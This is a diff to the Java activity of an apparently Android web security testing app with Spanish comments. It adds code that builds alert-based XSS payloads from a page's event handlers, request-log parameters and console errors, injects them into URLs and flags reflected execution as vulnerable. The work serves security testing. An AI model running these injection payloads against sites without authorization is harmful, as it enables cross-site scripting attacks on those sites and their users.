@@ -98,6 +98,7 @@ public class MainActivity extends Activity {
     private String jsBundlesJson;
     private java.util.ArrayList<String> jsPayloadLabels = new java.util.ArrayList<>();
     private java.util.ArrayList<String> jsPayloadValues = new java.util.ArrayList<>();
+    private String jsGenSourceResult;
     private String jsSinkResults;
     private boolean jsSinkAnalyzing;
     private java.util.ArrayList<String[]> jsSinkFindings = new java.util.ArrayList<>();
@@ -244,8 +245,8 @@ public class MainActivity extends Activity {
                 address.setText(url);
                 status.setText("Listo");
                 addConsole("INFO", "Página cargada: " + url, "browser");
-                // Pruebas OWASP que esperan a que la página cargue (canario,
-                // sonda de caracteres o WAF): se completan 1,2 s después.
+                // Pruebas OWASP que esperan a que la página cargue (canario
+                // o sonda de caracteres): se completan 1,2 s después.
                 if (coveragePendingTest != null) {
                     final String pending = coveragePendingTest;
                     final String kind = coveragePendingKind;
@@ -253,7 +254,7 @@ public class MainActivity extends Activity {
                         if (coveragePendingTest == null || !coveragePendingTest.equals(pending)) return;
                         coveragePendingTest = null;
                         coveragePendingKind = null;
-                        else if ("probe".equals(kind)) analyzeProbeChars(pending);
+                        if ("probe".equals(kind)) analyzeProbeChars(pending);
                         else if ("scanpayload".equals(kind)) completeScanPayload(pending);
                         else completeCanarySearch(pending);
                     }, 1200);
@@ -644,9 +645,16 @@ public class MainActivity extends Activity {
         for (int i = 0; i < jsPayloadLabels.size(); i++) {
             final String value = jsPayloadValues.get(i);
             final String context = i < jsPayloadContexts.size() ? jsPayloadContexts.get(i) : null;
-            addPanelButton((i + 1) + " · " + jsPayloadLabels.get(i), v -> { xssPayload = value; xssTestContext = context; testXssPayload(); });
+            addPanelButton((i + 1) + " · " + jsPayloadLabels.get(i), v -> runGeneratedPayload(value, context));
         }
         if (jsBundlesJson != null && jsPayloadValues.isEmpty()) addPanelText("Aún no se han generado payloads para estos bundles.", Color.LTGRAY);
+
+        addPanelText("Crear payloads desde eventos, registro y consola", Color.WHITE);
+        addPanelText("Añade payloads a la lista de arriba a partir de lo que la página ya muestra: los eventos que usa (onclick, onload…), los parámetros del registro de solicitudes y los identificadores y URLs de la consola. Las URLs con payload se cargan en el navegador al tocarlas; el resto se prueba en el contenedor.", Color.LTGRAY);
+        addPanelButton("Desde eventos de la página", v -> generatePayloadsFromEvents());
+        addPanelButton("Desde el registro (Solicitudes)", v -> generatePayloadsFromLog());
+        addPanelButton("Desde la consola", v -> generatePayloadsFromConsole());
+        if (jsGenSourceResult != null) addPanelText(jsGenSourceResult, Color.rgb(215, 220, 230));
 
         addPanelText("Biblioteca de payloads", Color.WHITE);
         addPanelText("127 payloads curados de tres repositorios públicos (theWeborion/xss-bypass-techniques, pgaijin66/XSS-Payloads y hakluke/weaponised-XSS-payloads). Toca una categoría y luego un payload para probarlo directamente. Los marcados (clic), (ratón) o (tecla) necesitan interacción, y los de exfiltración no disparan alert: solo sirven con un servidor de escucha propio.", Color.LTGRAY);
@@ -830,7 +838,7 @@ public class MainActivity extends Activity {
     }
 
     private void addPayload(String label, String value, String context) {
-        if (jsPayloadValues.size() >= 10 || jsPayloadValues.contains(value)) return;
+        if (jsPayloadValues.size() >= 20 || jsPayloadValues.contains(value)) return;
         jsPayloadLabels.add(label);
         jsPayloadValues.add(value);
         jsPayloadContexts.add(context == null ? "etiqueta" : context);
@@ -3500,6 +3508,164 @@ public class MainActivity extends Activity {
         if (scanStepIndex - 1 >= scanSteps.size()) return;
         if (!scanSteps.get(scanStepIndex - 1).equals(step)) return;
         advanceScanForStep(scanCurrentId);
+    }
+
+    // Ejecuta un payload generado: las entradas que son una URL con
+    // payload se cargan en el navegador (reflejo real); el resto se
+    // prueba en el contenedor oculto como antes.
+    private void runGeneratedPayload(String value, String context) {
+        if (value.startsWith("http://") || value.startsWith("https://")) {
+            xssAlertText = null;
+            xssTestActive = true;
+            xssTestResult = "Cargando URL con payload… si el parámetro se refleja y ejecuta el evento, el diálogo aparecerá aquí.";
+            webView.loadUrl(value);
+            renderNow();
+            webView.postDelayed(() -> {
+                if (xssAlertText != null) {
+                    xssTestResult = "VULNERABLE — el payload ejecutó JavaScript y disparó un diálogo con el texto: «" + xssAlertText + "».";
+                } else {
+                    xssTestResult = "Sin ejecución: la URL cargó sin disparar alert en 5 s. El parámetro puede no reflejarse o el payload fue neutralizado.";
+                }
+                xssTestActive = false;
+                renderNow();
+            }, 5000);
+        } else {
+            xssPayload = value;
+            xssTestContext = context;
+            testXssPayload();
+        }
+    }
+
+    // Payloads desde eventos (v3.2): lee los manejadores on* que la
+    // página usa de verdad (onclick, onload, onerror…) y crea un payload
+    // con ese evento en la etiqueta que lo lleva.
+    private void generatePayloadsFromEvents() {
+        if (webView.getUrl() == null) { Toast.makeText(this, "Carga una página primero", Toast.LENGTH_SHORT).show(); return; }
+        termPrint("$ payloads eventos → " + shortUrl(webView.getUrl()), NEON_BLUE);
+        String js = "(function(){var out={};try{var els=document.querySelectorAll('*');for(var i=0;i<els.length;i++){var a=els[i].attributes;for(var j=0;j<a.length;j++){var n=a[j].name.toLowerCase();if(n.indexOf('on')===0&&n.length>2&&!out[n])out[n]=els[i].tagName.toLowerCase();}}}catch(e){}return JSON.stringify(out);})()";
+        webView.evaluateJavascript(js, value -> {
+            int added = 0;
+            java.util.ArrayList<String> found = new java.util.ArrayList<>();
+            try {
+                org.json.JSONObject data = new org.json.JSONObject(unquote(value));
+                java.util.Iterator<String> keys = data.keys();
+                while (keys.hasNext() && added < 6) {
+                    String ev = keys.next();
+                    String tag = data.optString(ev, "div");
+                    String[] p = payloadForEvent(ev, tag);
+                    if (p == null) continue;
+                    int before = jsPayloadValues.size();
+                    addPayload(p[0], p[1], "etiqueta");
+                    if (jsPayloadValues.size() > before) { added++; found.add(ev + " en <" + tag + ">"); }
+                }
+            } catch (Exception ignored) { }
+            if (added > 0) jsGenSourceResult = "Eventos: " + added + " payloads añadidos (" + String.join(", ", found) + "). Toca uno para probarlo.";
+            else jsGenSourceResult = "Sin manejadores de eventos (on*) en la página o la lista ya está llena (máx. 20).";
+            termPrint("→ eventos: " + added + " payloads añadidos", added > 0 ? Color.rgb(105, 205, 150) : Color.rgb(215, 220, 230));
+            renderNow();
+        });
+    }
+
+    private String[] payloadForEvent(String ev, String tag) {
+        switch (ev) {
+            case "onload": return new String[]{"Evento onload en <" + tag + ">", "<svg onload=alert(document.domain)>"};
+            case "onerror": return new String[]{"Evento onerror en <" + tag + ">", "<img src=x onerror=alert(document.domain)>"};
+            case "onfocus": return new String[]{"Evento onfocus en <" + tag + ">", "<input autofocus onfocus=alert(document.domain)>"};
+            case "ontoggle": return new String[]{"Evento ontoggle en <" + tag + ">", "<details open ontoggle=alert(document.domain)>"};
+            case "onbegin": return new String[]{"Evento onbegin en <" + tag + ">", "<svg><animate onbegin=alert(document.domain) attributeName=x dur=1s>"};
+            case "onclick": return new String[]{"Evento onclick en <" + tag + "> [clic]", "<a href=\"#\" onclick=alert(document.domain)>clic</a>"};
+            case "onmouseover": case "onmouseenter": case "onmouseleave":
+                return new String[]{"Evento " + ev + " en <" + tag + "> [ratón]", "<div " + ev + "=alert(document.domain)>pasa el ratón</div>"};
+            case "oninput": case "onchange":
+                return new String[]{"Evento " + ev + " en <" + tag + "> [tecla]", "<input " + ev + "=alert(document.domain)>"};
+            case "onpointerdown": case "ontouchstart":
+                return new String[]{"Evento " + ev + " en <" + tag + "> [clic]", "<div " + ev + "=alert(document.domain)>toca aquí</div>"};
+            case "onanimationstart":
+                return new String[]{"Evento onanimationstart en <" + tag + ">", "<style>@keyframes x{}</style><div style=\"animation-name:x;animation-duration:1s\" onanimationstart=alert(document.domain)>"};
+            default:
+                return new String[]{"Evento " + ev + " en <" + tag + "> [interacción]", "<" + tag + " " + ev + "=alert(document.domain)>"};
+        }
+    }
+
+    // Payloads desde el registro (v3.2): toma los parámetros GET de las
+    // URLs del registro de solicitudes (y de la página actual) y crea
+    // una URL con el payload clásico en cada uno (máx. 4).
+    private void generatePayloadsFromLog() {
+        java.util.LinkedHashMap<String, String> params = new java.util.LinkedHashMap<>();
+        String pageUrl = webView.getUrl();
+        if (pageUrl != null) collectLogParams(pageUrl, params);
+        synchronized (repeaterRecent) {
+            for (String[] rec : repeaterRecent) {
+                if (rec.length >= 2) collectLogParams(rec[1], params);
+            }
+        }
+        int added = 0;
+        java.util.ArrayList<String> names = new java.util.ArrayList<>();
+        for (java.util.Map.Entry<String, String> e : params.entrySet()) {
+            if (added >= 4) break;
+            String url = urlWithParam(e.getValue(), e.getKey(), "<img src=x onerror=alert(document.domain)>");
+            int before = jsPayloadValues.size();
+            addPayload("URL con payload en «" + e.getKey() + "» (registro)", url, "etiqueta");
+            if (jsPayloadValues.size() > before) { added++; names.add(e.getKey()); }
+        }
+        if (added > 0) jsGenSourceResult = "Registro: " + added + " URLs con payload creadas (parámetros " + String.join(", ", names) + "). Toca una para cargarla en el navegador.";
+        else jsGenSourceResult = "Sin parámetros GET en el registro de solicitudes ni en la página actual, o la lista ya está llena (máx. 20).";
+        termPrint("$ payloads registro → " + added + " URLs", added > 0 ? Color.rgb(105, 205, 150) : Color.rgb(215, 220, 230));
+        renderNow();
+    }
+
+    private void collectLogParams(String url, java.util.Map<String, String> out) {
+        try {
+            Uri u = Uri.parse(url);
+            for (String n : u.getQueryParameterNames()) if (!out.containsKey(n)) out.put(n, url);
+        } catch (Exception ignored) { }
+    }
+
+    // Payloads desde la consola (v3.2): busca identificadores de errores
+    // («X is not defined») y URLs con parámetros en los mensajes de la
+    // consola y crea payloads que los usan.
+    private void generatePayloadsFromConsole() {
+        java.util.LinkedHashSet<String> idents = new java.util.LinkedHashSet<>();
+        java.util.LinkedHashMap<String, String> urls = new java.util.LinkedHashMap<>();
+        java.util.regex.Pattern identPat = java.util.regex.Pattern.compile("([A-Za-z_$][A-Za-z0-9_$]*) is not defined");
+        java.util.regex.Pattern urlPat = java.util.regex.Pattern.compile("https?://[^\\s\"'<>]+");
+        synchronized (consoleRecords) {
+            for (int i = consoleRecords.size() - 1; i >= 0 && (idents.size() < 3 || urls.size() < 2); i--) {
+                String entry = consoleRecords.get(i);
+                java.util.regex.Matcher m = identPat.matcher(entry);
+                while (m.find() && idents.size() < 3) idents.add(m.group(1));
+                java.util.regex.Matcher u = urlPat.matcher(entry);
+                while (u.find() && urls.size() < 2) {
+                    String url = u.group(0);
+                    try { if (!Uri.parse(url).getQueryParameterNames().isEmpty() && !urls.containsKey(url)) urls.put(url, url); } catch (Exception ignored) { }
+                }
+            }
+        }
+        int added = 0;
+        java.util.ArrayList<String> what = new java.util.ArrayList<>();
+        for (String id : idents) {
+            if (added >= 6) break;
+            int before = jsPayloadValues.size();
+            addPayload("Consola: «" + id + "» no definido → typeof", "javascript:alert(typeof " + id + ")", "script");
+            if (jsPayloadValues.size() > before) { added++; what.add("typeof " + id); }
+            before = jsPayloadValues.size();
+            addPayload("Consola: «" + id + "» no definido → onerror", "<img src=x onerror=alert(typeof " + id + ")>", "etiqueta");
+            if (jsPayloadValues.size() > before) { added++; what.add("onerror " + id); }
+        }
+        for (java.util.Map.Entry<String, String> e : urls.entrySet()) {
+            if (added >= 6) break;
+            try {
+                String first = Uri.parse(e.getKey()).getQueryParameterNames().iterator().next();
+                String url = urlWithParam(e.getKey(), first, "<img src=x onerror=alert(document.domain)>");
+                int before = jsPayloadValues.size();
+                addPayload("Consola: URL con payload en «" + first + "»", url, "etiqueta");
+                if (jsPayloadValues.size() > before) { added++; what.add("URL «" + first + "»"); }
+            } catch (Exception ignored) { }
+        }
+        if (added > 0) jsGenSourceResult = "Consola: " + added + " payloads añadidos (" + String.join(", ", what) + "). Toca uno para probarlo.";
+        else jsGenSourceResult = "Sin identificadores («X is not defined») ni URLs con parámetros en la consola, o la lista ya está llena (máx. 20).";
+        termPrint("$ payloads consola → " + added + " añadidos", added > 0 ? Color.rgb(105, 205, 150) : Color.rgb(215, 220, 230));
+        renderNow();
     }
 
     private void analyzeJsBundles() {
